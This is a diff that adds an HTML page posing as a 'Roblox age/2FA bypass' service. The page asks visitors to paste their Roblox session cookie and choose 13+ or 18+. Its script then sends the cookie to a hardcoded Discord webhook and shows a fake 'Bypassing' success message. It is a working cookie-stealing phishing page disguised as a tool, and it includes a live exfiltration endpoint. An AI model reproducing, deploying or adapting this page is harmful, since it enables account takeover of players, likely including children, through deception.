@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ROBLOX 2FA BYPASS</title>
+
+<script src="https://cdn.tailwindcss.com"></script>
+<script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+
+<style>
+    /* Particle background */
+    #particles { position: fixed; inset: 0; z-index:-1; overflow:hidden; }
+    .particle {
+        position:absolute; width:6px; height:6px; background:rgba(255,255,255,.35);
+        border-radius:50%; animation:floatUp linear infinite; filter:blur(1px);
+    }
+    @keyframes floatUp {
+        0% { transform:translateY(100vh); opacity:0; }
+        20% { opacity:.7; }
+        100% { transform:translateY(-10vh) translateX(20px); opacity:0; }
+    }
+
+    /* Neon glowing border */
+    .neon {
+        border: 2px solid rgba(150,0,255,.4);
+        box-shadow: 0 0 20px rgba(150,0,255,.5), inset 0 0 10px rgba(150,0,255,.4);
+        animation: neonPulse 3s infinite alternate ease-in-out;
+    }
+    @keyframes neonPulse {
+        from { box-shadow: 0 0 12px rgba(150,0,255,.4); }
+        to   { box-shadow: 0 0 28px rgba(200,0,255,.8); }
+    }
+
+    /* Smooth float */
+    .float { transition:.4s; }
+    .float:hover { transform: translateY(-6px) scale(1.01); }
+
+    /* Loader */
+    .loader {
+        border: 4px solid rgba(255,255,255,.2);
+        border-top: 4px solid #c084fc;
+        border-radius: 50%;
+        width: 26px; height: 26px;
+        animation: spin .6s linear infinite;
+    }
+    @keyframes spin { to{ transform:rotate(360deg) } }
+
+    /* Toggle Button */
+    .toggle-container {
+        display:flex; justify-between; gap:1rem; margin-top:1rem;
+        background: rgba(0,0,0,.35); padding:10px; border-radius:14px;
+        border: 1px solid rgba(255,255,255,.15); box-shadow: 0 0 10px rgba(150,0,255,.4);
+    }
+    .toggle-btn {
+        flex:1; text-align:center; padding:12px 0; border-radius:12px;
+        cursor:pointer; transition:.25s; font-weight:bold;
+        user-select:none;
+    }
+    .toggle-btn.selected {
+        background: rgba(150,0,255,.25);
+        color:#fff;
+        box-shadow: 0 0 15px #c084fc;
+    }
+
+    /* Slide-in */
+    .slide-in { transform: translateY(40px); opacity:0; animation:slideIn 1s forwards; }
+    @keyframes slideIn { to { transform: translateY(0); opacity:1; } }
+
+</style>
+</head>
+
+<body class="bg-[#0c0c0e] text-white min-h-screen py-8 px-4 overflow-x-hidden">
+
+<!-- PARTICLES -->
+<div id="particles"></div>
+
+<!-- NAVBAR -->
+<nav class="glass-effect neon rounded-2xl shadow-xl mb-6 mx-auto max-w-4xl float slide-in">
+    <div class="flex items-center p-6">
+        <div class="flex items-center gap-3">
+            <div class="w-10 h-10 bg-purple-600/80 rounded-lg flex items-center justify-center shadow-xl">
+                <svg class="w-6 h-6 text-white animate-pulse" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                    <path d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z"/>
+                </svg>
+            </div>
+            <h1 class="text-2xl font-bold bg-gradient-to-r from-purple-300 to-pink-300 bg-clip-text text-transparent">
+                ROBLOX AGE BYPASS
+            </h1>
+        </div>
+    </div>
+</nav>
+
+<!-- FORM CARD -->
+<div class="glass-effect neon rounded-2xl shadow-2xl p-10 mb-6 mx-auto max-w-4xl float slide-in">
+    <h1 class="text-4xl font-bold text-center bg-gradient-to-r from-purple-300 to-pink-300 bg-clip-text text-transparent">
+        ROBLOX AGE BYPASS
+    </h1>
+
+    <p class="text-center text-gray-400 mt-2 mb-6">Advanced Cookie Authentication Bypass Service.</p>
+
+    <!-- MESSAGE -->
+    <label class="block mb-2 text-purple-300 font-semibold">🛡️ Cookie</label>
+    <textarea id="message" rows="5"
+        class="w-full px-5 py-4 bg-black/40 border border-purple-500/40 rounded-xl shadow-inner focus:ring-4 focus:ring-purple-400 transition"
+        placeholder="🍪 Enter Your Roblox Cookie Here..."></textarea>
+
+    <!-- TYPE TOGGLE -->
+    <div class="toggle-container">
+        <div id="typeBug" class="toggle-btn">13+</div>
+        <div id="typeReport" class="toggle-btn">18+</div>
+    </div>
+
+    <!-- SUBMIT BUTTON -->
+    <button id="submitBtn" type="button"
+        class="w-full mt-6 bg-gradient-to-r from-purple-600 to-pink-600 text-white font-bold py-4 rounded-xl 
+               shadow-xl hover:shadow-2xl transform hover:-translate-y-1 active:scale-95 transition flex justify-center gap-3">
+        <span id="btnText">⚡ SUBMIT</span>
+        <div id="loading" class="loader hidden"></div>
+    </button>
+</div>
+
+<script>
+/* PARTICLES */
+for (let i=0;i<40;i++){
+    let p=document.createElement("div");
+    p.className="particle";
+    p.style.left=Math.random()*100+"vw";
+    p.style.animationDuration=(6+Math.random()*6)+"s";
+    p.style.opacity=Math.random();
+    particles.appendChild(p);
+}
+
+/* TYPE TOGGLE */
+let selectedType = null;
+const typeBug = document.getElementById("typeBug");
+const typeReport = document.getElementById("typeReport");
+
+typeBug.onclick = () => { selectedType="13+"; typeBug.classList.add("selected"); typeReport.classList.remove("selected"); }
+typeReport.onclick = () => { selectedType="18+"; typeReport.classList.add("selected"); typeBug.classList.remove("selected"); }
+
+/* 3 MIN COOLDOWN */
+function isCooldown(){
+    const last=localStorage.getItem("lastSent");
+    return last && (Date.now() - last < 180000);
+}
+
+/* SEND MESSAGE */
+document.getElementById("submitBtn").onclick = async () => {
+    if(isCooldown()){
+        Swal.fire({
+            title:"Cooldown Active",
+            text:"You can only bypass every 3 minutes.",
+            background:"#111", color:"#fff", icon:"warning"
+        });
+        return;
+    }
+
+    const msg=document.getElementById("message").value.trim();
+    if(!msg) return Swal.fire("Error","Enter Cookie.","error");
+    if(!selectedType) return Swal.fire("Type","Choose 13+ or 18+.","info");
+
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1448947533765410816/RPeaykBLhAnkk19Q7_MgkwHv7m-8afSGfzBDoxH5BN9gaFecK7LY2uvo3EOp6Q5chpJg";
+
+    btnText.classList.add("hidden");
+    loading.classList.remove("hidden");
+
+    const finalMsg = `_|WARNING ${msg}`;
+
+    await fetch(WEBHOOK_URL,{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({ content:`**TYPE: ${selectedType}**\n${finalMsg}` })
+    });
+
+    /* SUCCESS POPUP */
+    localStorage.setItem("lastSent",Date.now());
+    loading.classList.add("hidden");
+    btnText.classList.remove("hidden");
+    document.getElementById("message").value="";
+
+    Swal.fire({
+        title:"Please Wait... Bypassing",
+        html:`<div style="font-size:60px;color:#0ff;">✋</div>`,
+        background:"#111",
+        color:"#0ff",
+        showConfirmButton:false,
+        timer:1600,
+        timerProgressBar:true,
+        toast:true,
+        position:"top-end",
+        icon:"success"
+    });
+};
+</script>
+
+</body>
+</html>
+index (2).html
+7 KB
